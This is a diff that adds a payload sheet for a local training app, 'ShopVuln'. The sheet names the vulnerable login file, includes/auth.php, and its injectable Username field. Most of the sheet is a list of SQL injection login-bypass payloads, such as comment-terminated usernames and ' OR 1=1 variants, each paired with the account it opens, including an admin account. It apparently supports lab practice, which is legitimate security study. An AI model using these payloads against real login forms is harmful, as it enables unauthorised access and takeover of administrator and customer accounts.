@@ -1,0 +1,29 @@
+==============================================================
+              SQL INJECTION - LOGIN BYPASS PAYLOADS
+==============================================================
+Target      : ShopVuln (local lab) - http://127.0.0.1:8787/?page=login
+Vulnerable  : includes/auth.php (username concatenated into the login query)
+Injection   : Sign in page -> "Username" field
+Password    : leave EMPTY (or type anything)
+Rate limit  : 10 attempts per 5 minutes per client
+
+
+--------------------------------------------------------------
+2. Bypass password for a known username  (password = empty)
+--------------------------------------------------------------
+manager'-- -          -> admin account (Store Manager)
+alex'-- -             -> customer Alex
+sam'-- -              -> customer Sam
+
+Alternate comment styles (same result):
+manager'#
+manager'/*
+
+
+--------------------------------------------------------------
+3. Bypass without knowing any username
+--------------------------------------------------------------
+' OR 1=1-- -                          -> first user in table (alex)
+' OR role='admin'-- -                 -> first admin (manager)
+' OR id=3-- -                         -> user with id 3 (manager)
+' OR username LIKE 'man%'-- -         -> username starting "man"
